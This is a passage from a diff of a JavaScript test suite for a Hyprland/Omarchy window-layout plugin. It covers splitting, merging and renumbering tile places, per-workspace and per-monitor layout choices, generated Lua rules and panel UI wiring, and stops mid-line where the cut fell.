@@ -4,7 +4,7 @@ const childProcess = require("node:child_process")
 const fs = require("node:fs")
 const path = require("node:path")
 const Model = require("../Model.js")
-const { qmlFunction } = require("./qml-harness.js")
+const { qmlFunction, qmlLibrary } = require("./qml-harness.js")
 
 // --------------------------------------------------- lua interpreter bridge
 //
@@ -71,8 +71,9 @@ test("garbage weights degrade to something usable instead of throwing", () => {
 test("a layout cannot grow past the slot cap", () => {
   const wide = new Array(40).fill(1)
   assert.equal(Model.normalizeWeights(wide).length, Model.MAX_SLOTS)
-  let weights = Model.evenWeights(Model.MAX_SLOTS)
-  assert.equal(Model.addSlot(weights).length, Model.MAX_SLOTS)
+  const full = Model.normalizeLayout({ weights: Model.evenWeights(Model.MAX_SLOTS) })
+  assert.equal(Model.steppedShape(full, 1), null)
+  assert.equal(Model.splitPlace(full, 1, "across"), null)
 })
 
 // --------------------------------------------------------------- dividers
@@ -110,17 +111,249 @@ test("an out-of-range divider index is ignored rather than corrupting the layout
   assert.deepEqual(Model.setDivider([25, 50, 25], -1, 40, {}), [25, 50, 25])
 })
 
-// ------------------------------------------------------------ add / remove
+// ------------------------------------------------------------- shape edits
 
-test("adding a slot splits the widest one so the shape stays recognizable", () => {
-  assert.deepEqual(Model.addSlot([25, 50, 25]), [25, 25, 25, 25])
-  assert.deepEqual(Model.addSlot([100]), [50, 50])
+// Where each place is on screen, by its number: "x y w h" in percent.
+const spots = (layout, shape, windows) => {
+  const next = Model.normalizeLayout(Object.assign({}, layout, shape))
+  return Model.slotRects(next, windows || Model.totalCells(next.cells))
+    .map((r) => [r.x, r.y, r.w, r.h].map((v) => Math.round(v * 100)).join(" "))
+}
+
+test("a place keeps its number while a divider moves", () => {
+  // The first window has place 1. If the number went to the widest column, both
+  // windows would trade sides as soon as the divider passes the middle.
+  const even = Model.normalizeLayout({ id: "e", weights: [50, 50] })
+  const dragged = Model.resizedShape(even, 2, [40, 60], even.cells)
+  assert.deepEqual(spots(even, dragged), ["0 0 40 100", "40 0 60 100"])
+
+  // The document keeps it, and only when it says something new.
+  const stored = Model.normalizeLayout(Object.assign({}, even, dragged))
+  assert.deepEqual(stored.numbers, [1, 2])
+  assert.equal(Model.normalizeLayout(Object.assign({}, stored, { weights: [60, 40] })).numbers, undefined)
+  assert.deepEqual(Model.placeNumbers(Model.normalizeLayout({ weights: [25, 50, 25] })), [2, 1, 3])
+
+  // A list that does not name each place once is ignored.
+  for (const numbers of [[1, 1], [1], [1, 2, 3], [0, 1], ["a", 1], [1.5, 2], "21", null]) {
+    assert.equal(Model.normalizeLayout({ weights: [40, 60], numbers }).numbers, undefined, JSON.stringify(numbers))
+  }
+  assert.equal(Model.normalizeLayout({ kind: "grid", numbers: [1, 2] }).numbers, undefined)
+
+  // "Even out" is a new set of sizes too.
+  const focus = Model.normalizeLayout({ weights: [25, 50, 25] })
+  const evened = Model.shapeEven(focus.weights, focus.cells)
+  assert.deepEqual(Model.resizedShape(focus, 0, evened.weights, evened.cells).numbers, [2, 1, 3])
 })
 
-test("removing a slot hands its space to a neighbour", () => {
-  assert.deepEqual(Model.removeSlot([25, 50, 25], 1), [75, 25])
-  assert.deepEqual(Model.removeSlot([25, 50, 25], 0), [75, 25])
-  assert.deepEqual(Model.removeSlot([100], 0), [100])
+test("a window past the last place does not move the ones that are open", () => {
+  // The stack is in the first column here, which is not the last to fill.
+  const layout = { weights: [60, 40], overflow: "first" }
+  assert.deepEqual(spots(layout, {}, 2), ["0 0 60 100", "60 0 40 100"])
+  assert.deepEqual(spots(layout, {}, 3), ["0 0 60 50", "60 0 40 100", "0 50 60 50"])
+
+  for (const overflow of ["last", "first", "extend"]) {
+    for (const weights of [[60, 40], [40, 60], [25, 50, 25], [50, 25, 25], [20, 30, 50]]) {
+      const spec = Model.normalizeLayout({ weights, overflow })
+      const base = Model.placeAddresses(spec, weights.length).map((at) => at.slot)
+      for (let n = weights.length + 1; n <= 8; n++) {
+        assert.deepEqual(Model.placeAddresses(spec, n).map((at) => at.slot).slice(0, weights.length), base,
+          `${overflow} ${weights} with ${n} windows`)
+      }
+    }
+  }
+})
+
+test("a split cuts one place, and the new half has the last number", () => {
+  const focus = Model.normalizeLayout({ weights: [25, 50, 25] })
+  assert.deepEqual(spots(focus, Model.splitPlace(focus, 1, "across")),
+    ["25 0 50 50", "0 0 25 100", "75 0 25 100", "25 50 50 50"])
+  assert.deepEqual(spots(focus, Model.splitPlace(focus, 1, "along")),
+    ["25 0 25 100", "0 0 25 100", "75 0 25 100", "50 0 25 100"])
+
+  // In a layout of rows the two directions trade places.
+  const rows = Model.normalizeLayout({ weights: [50, 50], orientation: "rows" })
+  assert.deepEqual(spots(rows, Model.splitPlace(rows, 1, "along")), ["0 0 100 25", "0 50 100 50", "0 25 100 25"])
+
+  // Half of a column that is cut already: only this half is cut again.
+  const stacked = Model.normalizeLayout({ weights: [60, 40], cells: [1, 2] })
+  assert.deepEqual(spots(stacked, Model.splitPlace(stacked, 3, "along")),
+    ["0 0 60 100", "60 0 40 50", "60 50 20 50", "80 50 20 50"])
+  assert.deepEqual(spots(stacked, Model.splitPlace(stacked, 3, "across")),
+    ["0 0 60 100", "60 0 40 50", "60 50 40 25", "60 75 40 25"])
+
+  assert.equal(Model.splitPlace(focus, 9, "along"), null)
+  assert.equal(Model.splitPlace(Model.normalizeLayout({ kind: "grid" }), 1, "along"), null)
+})
+
+test("a cut goes through the tile that is drawn", () => {
+  // Three windows in two places: tile 3 is the lower half of a stack that the
+  // layout does not have. The cut writes the stack down first.
+  const main = Model.normalizeLayout({ weights: [60, 40] })
+  assert.deepEqual(spots(main, Model.splitPlace(main, 3, "along", 3)),
+    ["0 0 60 100", "60 0 40 50", "60 50 20 50", "80 50 20 50"])
+  // A cut somewhere else leaves the stack a stack.
+  assert.equal(Model.totalCells(Model.splitPlace(main, 1, "across", 3).cells), 3)
+
+  // The windows that get a place stay where they are, also in another column.
+  const first = Model.normalizeLayout({ weights: [60, 40], overflow: "first" })
+  const grown = Model.growForCount(first.weights, first.cells, "first", 3)
+  assert.deepEqual(spots(first, Model.resizedShape(first, 3, grown.weights, grown.cells)), spots(first, {}, 3))
+})
+
+test("places that join or go close up the numbers above them", () => {
+  const spec = Model.normalizeLayout({ weights: [60, 40], cells: [1, [50, { weight: 50, parts: [50, 50] }]] })
+  assert.deepEqual(spots(spec, {}), ["0 0 60 100", "60 0 40 50", "60 50 20 50", "80 50 20 50"])
+
+  // The innermost cut is undone first.
+  const once = Model.mergePlaces(spec, 4)
+  assert.deepEqual(spots(spec, once), ["0 0 60 100", "60 0 40 50", "60 50 40 50"])
+  assert.deepEqual(once.moved, { 1: 1, 2: 2, 3: 3, 4: 3 })
+  const column = Model.mergePlaces(spec, 2)
+  assert.deepEqual(spots(spec, column), ["0 0 60 100", "60 0 40 100"])
+  assert.deepEqual(column.moved, { 1: 1, 2: 2, 3: 2, 4: 2 })
+  assert.equal(Model.mergePlaces(spec, 1), null)
+
+  // A place that goes leaves its room to the one before it.
+  const focus = Model.normalizeLayout({ weights: [25, 50, 25] })
+  const without = Model.removePlace(focus, 1)
+  assert.deepEqual(spots(focus, without), ["0 0 75 100", "75 0 25 100"])
+  assert.deepEqual(without.moved, { 1: 0, 2: 1, 3: 2 })
+  assert.deepEqual(spots(focus, Model.removePlace(focus, 2)), ["0 0 75 100", "75 0 25 100"])
+  assert.deepEqual(spots(spec, Model.removePlace(spec, 3)), ["0 0 60 100", "60 0 40 50", "60 50 40 50"])
+  assert.deepEqual(spots(spec, Model.removePlace(spec, 2)), ["0 0 60 100", "60 0 20 100", "80 0 20 100"])
+  assert.equal(Model.removePlace(Model.normalizeLayout({ weights: [100] }), 1), null)
+})
+
+test("the menu of a place offers what can be done with it", () => {
+  const spec = Model.normalizeLayout({ weights: [60, 40], cells: [1, 2] })
+  assert.deepEqual(Model.placeActions(spec, 1), { split: true, merge: false, remove: "column" })
+  assert.deepEqual(Model.placeActions(spec, 2), { split: true, merge: true, remove: "place" })
+  assert.equal(Model.placeActions(Model.normalizeLayout({ weights: [50, 50], orientation: "rows" }), 1).remove, "row")
+  assert.deepEqual(Model.placeActions(Model.normalizeLayout({ weights: [100] }), 1), { split: true, merge: false, remove: "" })
+  assert.equal(Model.placeActions(Model.normalizeLayout({ weights: Model.evenWeights(Model.MAX_SLOTS) }), 1).split, false)
+  // A tile that only an extra window draws can be cut, and there is nothing to
+  // take out of the layout.
+  assert.deepEqual(Model.placeActions(Model.normalizeLayout({ weights: [60, 40] }), 3), { split: true, merge: false, remove: "" })
+})
+
+test("the column buttons keep an even layout even, and less undoes more", () => {
+  const step = (layout, by) => Object.assign({}, layout, Model.steppedShape(layout, by))
+  const plain = ({ weights, cells }) => ({ weights, cells })
+  const layout = (weights, cells) => Model.normalizeLayout({ weights, cells })
+
+  const thirds = step(layout([50, 50]), 1)
+  assert.deepEqual(spots(thirds, {}), ["0 0 33 100", "33 0 33 100", "67 0 33 100"])
+  assert.deepEqual(plain(step(thirds, -1)), { weights: [50, 50], cells: [[100], [100]] })
+  assert.deepEqual(step(layout([100]), 1).weights, [50, 50])
+
+  // A shape with a main column keeps it, and no place moves to another number.
+  const wide = step(layout([62, 38]), 1)
+  assert.deepEqual(spots(wide, {}), ["0 0 31 100", "62 0 38 100", "31 0 31 100"])
+  assert.deepEqual(plain(step(wide, -1)), { weights: [62, 38], cells: [[100], [100]] })
+  assert.deepEqual(step(layout([20, 60, 20]), -1).weights, [20, 80])
+
+  // The column that is cut into places stays, and the other one goes.
+  assert.deepEqual(plain(step(layout([60, 20, 20], [1, 1, 2]), -1)), { weights: [60, 40], cells: [[100], [50, 50]] })
+  assert.deepEqual(plain(step(layout([60, 20, 20], [1, 2, 1]), -1)), { weights: [60, 40], cells: [[100], [50, 50]] })
+
+  assert.equal(Model.steppedShape(layout([100]), -1), null)
+  assert.equal(Model.steppedShape(Model.normalizeLayout({ kind: "grid" }), 1), null)
+})
+
+test("a place carried onto the edge of another takes its number along", () => {
+  // Carry the first column onto the top of the second: the column it came from
+  // is gone, the one it landed on is cut into a top and a bottom, and the third
+  // takes its share of the room.
+  const three = Model.normalizeLayout({ weights: [100 / 3, 100 / 3, 100 / 3] })
+  const dropped = Model.movePlace(three, 1, 2, "top")
+  assert.deepEqual(spots(three, dropped), ["0 0 50 50", "0 50 50 50", "50 0 50 100"])
+  assert.deepEqual(dropped.moved, { 1: 1, 2: 2, 3: 3 })
+
+  // Onto a side instead, and the target becomes two columns.
+  assert.deepEqual(spots(three, Model.movePlace(three, 1, 3, "right")), ["75 0 25 100", "0 0 50 100", "50 0 25 100"])
+
+  // A part of a column takes either cut. Along the grain it divides, which is
+  // what makes a stacked half into two columns.
+  const split = Model.normalizeLayout({ weights: [60, 40], cells: [1, 2] })
+  assert.deepEqual(Model.dropDirections(split, 2), { left: true, right: true, top: true, bottom: true })
+  assert.deepEqual(spots(split, Model.movePlace(split, 1, 2, "left")), ["0 0 50 50", "50 0 50 50", "0 50 100 50"])
+  assert.deepEqual(spots(split, Model.movePlace(split, 1, 2, "bottom")), ["0 25 100 25", "0 0 100 25", "0 50 100 50"])
+  // Inside one column too.
+  assert.deepEqual(spots(split, Model.movePlace(split, 3, 2, "right")), ["0 0 60 100", "60 0 20 100", "80 0 20 100"])
+
+  const rows = Model.normalizeLayout({ weights: [50, 50], orientation: "rows" })
+  assert.deepEqual(spots(rows, Model.movePlace(rows, 1, 2, "left")), ["0 0 50 100", "50 0 50 100"])
+
+  // Nonsense is refused rather than half-applied.
+  assert.equal(Model.movePlace(three, 1, 1, "top"), null)
+  assert.equal(Model.movePlace(three, 1, 9, "top"), null)
+  assert.equal(Model.movePlace(three, 1, 2, "middle"), null)
+  assert.equal(Model.movePlace(Model.normalizeLayout({ kind: "grid" }), 1, 2, "top"), null)
+})
+
+test("the apps follow when the numbers of their places change", () => {
+  const config = Model.normalizeConfig({
+    layouts: [{ id: "mine", weights: [25, 50, 25] }, { id: "other", weights: [50, 50] }],
+    profiles: [
+      { name: "home", fallback: "other", assignments: { 1: "mine", 3: "other" }, monitors: { "DP-1": "mine" },
+        pins: { left: { workspace: "1", slots: [2] }, middle: { workspace: "1", slots: [1] },
+          both: { workspace: "1", slots: [1, 3] }, side: { workspace: "5", slots: [3] }, far: { workspace: "3", slots: [2] } },
+        catches: { mine: { term: [3], gone: [1] }, other: { term: [2] } } },
+      { name: "work", fallback: "mine", pins: { chat: { workspace: "7", slots: [3] } } }
+    ], activeProfile: "home"
+  })
+  // Without the middle column the left one is place 1, and the right one is 2.
+  Model.applyShape(config, "mine", Model.removePlace(config.layouts[0], 1), { 5: "DP-1" })
+  const [home, work] = config.profiles
+  assert.deepEqual(config.layouts[0].weights, [75, 25])
+  assert.deepEqual(Object.keys(home.pins).map((app) => [app, home.pins[app].slots]),
+    [["left", [1]], ["middle", []], ["both", [2]], ["side", [2]], ["far", [2]]])
+  assert.deepEqual(Object.keys(home.catches.mine), ["term"])
+  assert.deepEqual(home.catches.mine.term.slots, [2])
+  assert.deepEqual(home.catches.other.term.slots, [2])
+  assert.deepEqual(work.pins.chat.slots, [2])
+
+  // The apps of places that join share the place that stays.
+  const joined = Model.normalizeConfig({
+    layouts: [{ id: "mine", weights: [60, 40], cells: [1, 2] }],
+    profiles: [{ name: "a", fallback: "mine", pins: { x: { workspace: "1", slots: [2] }, y: { workspace: "1", slots: [2, 3] } } }]
+  })
+  Model.applyShape(joined, "mine", Model.mergePlaces(joined.layouts[0], 3), {})
+  assert.deepEqual([joined.profiles[0].pins.x.slots, joined.profiles[0].pins.y.slots], [[2], [2]])
+})
+
+test("an empty place trades its number, so the window goes there", () => {
+  const focus = Model.normalizeLayout({ weights: [25, 50, 25] })
+  const traded = Model.swappedNumbers(focus, 1, 3)
+  assert.deepEqual(spots(focus, traded), ["75 0 25 100", "0 0 25 100", "25 0 50 100"])
+  // On another workspace with this layout the apps stay in their columns.
+  assert.deepEqual(traded.moved, { 1: 3, 3: 1 })
+  assert.equal(Model.swappedNumbers(focus, 1, 1), null)
+  assert.equal(Model.swappedNumbers(focus, 1, 4), null)
+
+  assert.equal(Model.changesShape(focus, traded), true)
+  assert.equal(Model.changesShape(focus, Model.resizedShape(focus, 0, focus.weights, focus.cells)), false)
+  assert.equal(Model.changesShape(focus, null), false)
+})
+
+test("a swap of two tiles moves the windows that are in them", { skip: !luaAvailable }, () => {
+  assert.equal(Model.swapWindowsLua("1", 1, 1), "")
+  assert.equal(Model.swapWindowsLua("1", 0, 2), "")
+  const out = runLua([
+    lua_prelude(), Model.LUA_RUNTIME, Model.layoutSpecLua({ id: "f", weights: [25, 50, 25] }),
+    "SWAPS = {}",
+    "hl.dsp.window.swap = function(spec) return spec end",
+    "hl.dispatch = function(spec) SWAPS[#SWAPS + 1] = spec.window .. ' ' .. spec.target end",
+    "local function target(address, class)",
+    "  return { window = { address = address, class = class, workspace = { id = 1 } }, place = function() end }",
+    "end",
+    // The pinned app is the third window and takes place 1.
+    "W.slots['1'] = { mail = { 1 } }",
+    "W.place('f', { area = { x = 0, y = 0, w = 100, h = 100 }, targets = { target('0xa', 'a'), target('0xb', 'b'), target('0xc', 'mail') } })",
+    Model.swapWindowsLua("1", 2, 3), Model.swapWindowsLua("1", 2, 4), Model.swapWindowsLua("9", 1, 2),
+    "print(table.concat(SWAPS, '|'))"
+  ].join("\n"))
+  assert.equal(out.trim(), "address:0xa address:0xb")
 })
 
 // --------------------------------------------------------------- geometry
@@ -355,24 +588,155 @@ test("a fresh config ships the preset library and one profile", () => {
   const config = Model.defaultConfig()
   assert.equal(config.profiles.length, 1)
   assert.equal(config.activeProfile, "default")
-  assert.equal(config.profiles[0].fallback, "dwindle")
   assert.ok(config.layouts.length >= 8)
+  // An install changes nothing on its own. Omarchy has a default layout of its
+  // own, and a rule from here would replace it on every workspace.
+  assert.equal(config.profiles[0].fallback, Model.UNMANAGED)
+  for (const workspace of [1, 7, 121, "name:code"]) {
+    assert.equal(Model.isWorkspaceManaged(config, workspace, "DP-1"), false, String(workspace))
+  }
+  assert.doesNotMatch(Model.generateLua(config, [1, 2, 3], {}, { "DP-1": 0 }), /^W\.set_workspace\(/m)
+  assert.equal(Model.statusLine(config, 1, ""), "workspace 1 · Omarchy layout · from Omarchy · profile default")
+})
+
+test("a choice to leave a workspace alone works at each level", () => {
+  const config = Model.normalizeConfig({
+    layouts: [{ id: "focus", weights: [25, 50, 25] }],
+    profiles: [{ name: "d", fallback: "focus", monitors: { "DP-2": "hyprland" },
+      assignments: { 3: "hyprland", 12: "master" } }]
+  })
+  const managed = (ws, mon) => Model.isWorkspaceManaged(config, ws, mon)
+  assert.equal(managed(1, "DP-1"), true, "the default of the profile")
+  assert.equal(managed(3, "DP-1"), false, "an exception for one workspace")
+  assert.equal(managed(11, "DP-2"), false, "an exception for one monitor")
+  assert.equal(managed(12, "DP-2"), true, "a workspace beats its monitor")
+  const lua = Model.generateLua(config, [1, 3, 11, 12], { 11: "DP-2", 12: "DP-2" })
+  assert.match(lua, /^W\.set_workspace\("1", "lua:omarchy-wsl-focus"\)$/m)
+  assert.match(lua, /^W\.set_workspace\("12", "master"\)$/m)
+  assert.doesNotMatch(lua, /^W\.set_workspace\("(3|11)"/m)
+
+  // The marker is only written when something else would claim the workspace.
+  const draft = JSON.parse(JSON.stringify(config))
+  Model.releaseWorkspace(draft, draft.profiles[0], 12, "DP-2")
+  assert.equal(draft.profiles[0].assignments["12"], undefined)
+  Model.releaseWorkspace(draft, draft.profiles[0], 1, "DP-1")
+  assert.equal(draft.profiles[0].assignments["1"], "hyprland")
+
+  // No layout can take the name, or a workspace could never be let go.
+  const taken = Model.normalizeConfig({ layouts: [{ id: "hyprland", weights: [50, 50] }, { id: "monocle", weights: [50, 50] }] })
+  assert.equal(taken.layouts.some((l) => Model.isReservedLayout(l.id)), false)
+  // An older document says what it said before.
+  assert.equal(Model.normalizeProfile({ fallback: "dwindle" }, []).fallback, "dwindle")
+  assert.equal(Model.isWorkspaceManaged({ profiles: [Model.normalizeProfile({ fallback: "dwindle" }, [])] }, 4), true)
+})
+
+test("the library starts with the choice to let Omarchy decide", () => {
+  const config = Model.normalizeConfig({ layouts: [{ id: "mine", name: "Mine", weights: [70, 30] }] })
+  const library = Model.layoutLibrary(config)
+  assert.deepEqual(library.map((entry) => entry.id), ["hyprland", "dwindle", "master", "scrolling", "monocle", "mine"])
+  assert.deepEqual(library.map((entry) => entry.builtin), [true, true, true, true, true, false])
+  assert.equal(library[5].note, "Mine: 70 / 30")
+  // Each entry is a valid choice for a workspace, and each picture draws.
+  for (const entry of library) {
+    const profile = Model.normalizeProfile({ assignments: { 1: entry.id } }, config.layouts)
+    assert.equal(profile.assignments["1"], entry.id)
+    if (entry.thumb) assert.ok(Model.slotRects(entry.thumb, 3).length > 0, entry.id)
+  }
+  // A drag changes the layout in memory. The library must show that one.
+  assert.equal(library[5].thumb, config.layouts[0])
+})
+
+test("the panel can say where the layout of a workspace comes from", () => {
+  const config = Model.normalizeConfig({ profiles: [{ name: "default", assignments: { 1: "focus", 2: "hyprland" },
+    monitors: { "DP-1": "golden" } }] })
+  assert.equal(Model.layoutSource(config, 1, "DP-1"), "workspace")
+  assert.equal(Model.layoutSource(config, 2, "DP-1"), "")
+  assert.equal(Model.layoutSource(config, 3, "DP-1"), "monitor")
+  assert.equal(Model.layoutSource(config, 3, "eDP-1"), "")
+  // Without its own choice, workspace 1 follows the monitor. On another
+  // monitor it has nothing to follow.
+  assert.equal(Model.inheritsLayout(config, 1, "DP-1"), true)
+  assert.equal(Model.inheritsLayout(config, 1, "eDP-1"), false)
+  config.profiles[0].fallback = "even"
+  assert.equal(Model.layoutSource(config, 3, "eDP-1"), "all")
+  assert.equal(Model.inheritsLayout(config, 1, "eDP-1"), true)
+  assert.match(Model.statusLine(config, 3, "eDP-1"), /Even \(50 \/ 50\) · from profile default/)
+  assert.match(Model.statusLine(config, 3, "DP-1"), /from monitor DP-1/)
+})
+
+test("a wide pick knows which narrower choices it takes away", () => {
+  const config = Model.normalizeConfig({ profiles: [{ name: "default", assignments: { 1: "focus", 2: "even", 3: "main" },
+    monitors: { "DP-1": "golden" } }] })
+  const on = { 1: "DP-1", 2: "eDP-1", 3: "DP-1" }
+  const count = (target, monitor) => Model.overruledChoices(config, { target, monitor, workspaceMonitors: on })
+  assert.deepEqual(count("workspace", "DP-1"), { workspaces: 0, monitors: 0 })
+  assert.deepEqual(count("monitor", "DP-1"), { workspaces: 2, monitors: 0 })
+  assert.deepEqual(count("all", "DP-1"), { workspaces: 3, monitors: 1 })
+  // The count is right: this is what the pick does.
+  for (const [target, left] of [["workspace", 3], ["monitor", 1], ["all", 0]]) {
+    const draft = JSON.parse(JSON.stringify(config))
+    Model.claimLayout(draft, draft.profiles[0], { target, workspace: "1", monitor: "DP-1", workspaceMonitors: on }, "thirds")
+    assert.equal(Object.keys(draft.profiles[0].assignments).length, left, target)
+  }
+})
+
+test("even out keeps each place and makes them equal", () => {
+  const shape = Model.shapeEven([70, 30], [[100], [20, { weight: 80, parts: [90, 10] }]])
+  assert.deepEqual(shape.weights, [50, 50])
+  assert.equal(Model.totalCells(shape.cells), 4)
+  const rects = Model.slotRects({ weights: shape.weights, cells: shape.cells }, 4)
+  assert.deepEqual(rects.map((rect) => [rect.w, rect.h]), [[0.5, 1], [0.5, 0.5], [0.25, 0.5], [0.25, 0.5]])
+})
+
+test("the workspace strip reaches both edges", () => {
+  const ten = Model.stripBoxes(Array(10).fill(34), 398, 4)
+  assert.equal(ten[0].x, 0)
+  assert.equal(ten[9].x + ten[9].width, 398)
+  assert.ok(ten.every((box) => box.row === 0 && box.width >= 36 && box.width <= 37))
+  for (let i = 1; i < 10; i++) assert.ok(Math.abs(ten[i].x - ten[i - 1].x - ten[i - 1].width - 4) <= 1)
+  // A second row uses the same size as the first one.
+  const twelve = Model.stripBoxes(Array(12).fill(34), 398, 4)
+  assert.deepEqual(twelve.slice(9).map((box) => box.row), [0, 1, 1])
+  assert.ok(Math.abs(twelve[10].width - twelve[0].width) <= 1)
+  // 2 chips do not become 2 wide bars.
+  assert.equal(Model.stripBoxes([34, 34], 398, 4)[1].width, 51)
+  assert.deepEqual(Model.stripBoxes([], 398, 4), [])
+})
+
+test("the arrow keys walk the panel from section to section", () => {
+  const zones = [
+    { key: "strip", count: 10, columns: 10 }, { key: "empty", count: 0, columns: 4 },
+    { key: "library", count: 14, columns: 6 }, { key: "search", count: 1, columns: 1 }
+  ]
+  const move = (zone, index, dx, dy) => {
+    const next = Model.movedCursor(zones, zone, index, dx, dy)
+    return next && next.zone + " " + next.index
+  }
+  assert.equal(move("strip", 0, 1, 0), "strip 1")
+  assert.equal(move("strip", 9, 1, 0), "strip 9")
+  // Down skips a section with nothing in it, and lands below the same spot.
+  assert.equal(move("strip", 0, 0, 1), "library 0")
+  assert.equal(move("strip", 9, 0, 1), "library 5")
+  assert.equal(move("library", 2, 0, 1), "library 8")
+  assert.equal(move("library", 10, 0, 1), "library 13", "the last row is short")
+  assert.equal(move("library", 13, 0, 1), "search 0")
+  assert.equal(move("search", 0, 0, -1), "library 12")
+  assert.equal(move("library", 5, 0, -1), "strip 9")
+  assert.equal(move("strip", 3, 0, -1), "strip 3")
+  assert.equal(move("search", 0, 0, 1), "search 0")
+  // A section can lose stops, or go away, while the cursor is in it.
+  assert.equal(move("library", 40, 1, 0), "library 13")
+  assert.equal(move("empty", 0, 0, 1), null)
+  assert.equal(move("", 0, 0, 1), null)
 })
 
 test("restoring defaults hands every workspace back to Hyprland", () => {
   // What the Restore defaults button writes. The reset is only real if no
-  // workspace is left claimed and the fallback is a built-in, otherwise the
-  // user would still be tiling under this plugin after asking not to.
+  // workspace is left claimed, otherwise the user would still be tiling under
+  // this plugin after asking not to.
   const fresh = Model.defaultConfig()
   assert.deepEqual(fresh.profiles[0].assignments, {})
-  assert.ok(Model.isBuiltin(fresh.profiles[0].fallback))
-
-  for (let w = 1; w <= 10; w++) {
-    assert.equal(Model.layoutIdForWorkspace(fresh, w), "dwindle", `workspace ${w}`)
-  }
-
-  const lua = Model.generateLua(fresh, [1, 4, 7])
-  assert.doesNotMatch(lua, /^W\.set_workspace\([^\n]*"lua:omarchy-wsl-/m)
+  assert.doesNotMatch(Model.generateLua(fresh, [1, 4, 7]), /^W\.set_workspace\(/m)
 })
 
 test("restoring defaults is wired to a two-press button", () => {
@@ -381,7 +745,7 @@ test("restoring defaults is wired to a two-press button", () => {
   assert.match(qml, /store\.save\(Model\.defaultConfig\(\)\)/)
   // Guarded by the same arm-then-confirm as the delete buttons, and Escape
   // disarms so a primed reset cannot outlive the panel.
-  assert.match(qml, /root\.armDelete\("restore"\)\) root\.restoreDefaults\(\)/)
+  assert.match(qml, /key === "restore" && root\.armDelete\("restore"\)\) root\.restoreDefaults\(\)/)
   assert.match(qml, /if \(root\.armedDelete !== ""\) root\.armedDelete = ""/)
 })
 
@@ -508,6 +872,7 @@ test("built-in layouts pass through, ours are namespaced under lua:", () => {
 
 test("generated Lua registers every layout and rules every managed workspace", () => {
   const config = Model.defaultConfig()
+  config.profiles[0].fallback = "dwindle"
   const lua = Model.generateLua(config, [1, 2, 3])
   for (const layout of config.layouts) {
     assert.match(lua, new RegExp(`W\\.register\\("${layout.id}"\\)`), `register ${layout.id}`)
@@ -750,16 +1115,16 @@ test("the search reads names as well as classes, and running beats installed", (
     ["Firefox", "Firefox Developer Edition"]
   )
 
-  // A row carries what it takes to launch it.
+  // A row says whether something on the machine can open it.
   const row = Model.searchApps(config, 3, catalog, "chromium").rows[0]
-  assert.equal(row.command, "chromium")
+  assert.equal(row.launcher, "app")
   assert.equal(row.running, false)
 
   // A bare string is still a valid catalogue entry — a window class with no
   // desktop entry behind it.
   const plain = Model.searchApps(config, 3, ["mpv"], "mpv").rows[0]
   assert.equal(plain.name, "mpv")
-  assert.equal(plain.command, "")
+  assert.equal(plain.launcher, "none")
 })
 
 test("opening an app can follow it to the destination workspace", () => {
@@ -793,7 +1158,7 @@ test("manual launches follow the profile setting while login launches stay silen
   assert.match(panel, /readonly property bool followLaunches: Model\.activeProfile\(config\)\.followLaunch/)
   assert.match(panel, /target\.followLaunch = !target\.followLaunch/)
   assert.match(panel, /sync\.launch\(command, workspace, followNext\)/)
-  assert.match(panel, /root\.requestLaunch\(String\(root\.selectedWorkspace\), root\.followLaunches\)/)
+  assert.match(panel, /onOpenRequested: root\.requestLaunch\(String\(root\.selectedWorkspace\), root\.followLaunches\)/)
   assert.match(panel, /root\.launchMissing\(plan\[i\]\.workspace, plan\[i\]\.apps, false\)/)
   assert.match(sync, /function launch\(command, workspaceId, follow\)/)
   assert.match(sync, /Model\.launchAppLua\(command, workspaceId, follow\)/)
@@ -1039,11 +1404,7 @@ test("a catch is refused everywhere it could not mean anything", () => {
   assert.equal(Model.normalizeCatch([]), null)
 })
 
-test("a catch is a place number, so a drop renumbers it with the pins", () => {
-  // The bug docs/development.md warns about, one level over: remove a place and every
-  // other number moves. A catch that was not renumbered would quietly point
-  // at someone else's tile.
-  const layout = { id: "split", name: "Split", weights: [50, 50], cells: [1, 1] }
+test("a catch is a place number, so a swap renumbers it with the pins", () => {
   const rules = { kitty: { slots: [2] }, foot: { slots: [1] } }
   const swapped = Model.swappedCatches(rules, 1, 2)
   assert.deepEqual(swapped.kitty.slots, [1])
@@ -1051,11 +1412,6 @@ test("a catch is a place number, so a drop renumbers it with the pins", () => {
   // The name survives the round trip through a pin, which has nowhere to keep it.
   assert.equal(Model.swappedCatches({ kitty: { slots: [1], name: "Kitty" } }, 1, 2).kitty.name,
     "Kitty")
-  // A drop reshapes and renumbers in one go, exactly as it does for pins.
-  const dropped = Model.movedCatches(layout, rules, 1, 2, "bottom")
-  assert.ok(dropped !== null, "the drop was accepted")
-  assert.ok(dropped.kitty.slots.length > 0 && dropped.foot.slots.length > 0,
-    "both claims survive with places")
 })
 
 test("a slot reaches the layout as a class it can compare, or not at all", () => {
@@ -1265,8 +1621,11 @@ test("pinning an app is wired to a click and brings its open windows along", () 
   // Aiming at a tile in the canvas is what gives a pin its slot.
   assert.match(qml, /function selectSlot\(slot\)/)
   assert.match(qml, /onSlotClicked: function\(slot\) \{ root\.selectSlot\(slot\) \}/)
-  // Typing into the search must not reach the panel's single-key shortcuts.
-  assert.match(qml, /blocked:.*appSearch\.activeFocus/)
+  // A letter in a text field must not move the keyboard cursor of the panel.
+  assert.match(qml, /blocked: apps\.editing \|\| layoutTitle\.renaming \|\| \(root\.creatingProfile && profileInput\.activeFocus\)/)
+  // A field that is hidden keeps the focus, so it must not block the keys.
+  const editor = fs.readFileSync(path.join(__dirname, "..", "AppPinEditor.qml"), "utf8")
+  assert.match(editor, /readonly property bool editing: opened && \(/)
 
   const sync = fs.readFileSync(path.join(__dirname, "..", "HyprlandSync.qml"), "utf8")
   assert.match(sync, /function gather\(match, workspaceId\)/)
@@ -1285,12 +1644,11 @@ test("pinning an app is wired to a click and brings its open windows along", () 
   assert.match(qml, /function launchMissing\(workspace, list, follow\)/)
   // One window per place the app was given, not one per app.
   assert.match(qml, /for \(var c = 0; c < wanted; c\+\+\) \{\s*sync\.launch/)
-  assert.match(qml, /onClicked: root\.requestLaunch\(String\(root\.selectedWorkspace\), root\.followLaunches\)/)
 })
 
 test("clicking a workspace goes there, because a layout is edited by watching it", () => {
   const qml = fs.readFileSync(path.join(__dirname, "..", "Panel.qml"), "utf8")
-  const click = /root\.selectWorkspace\(chip\.modelData\)[\s\S]{0,400}?if \(root\.bar\) root\.bar\.run\(root\.focusCommandFor\(chip\.modelData\)\)/
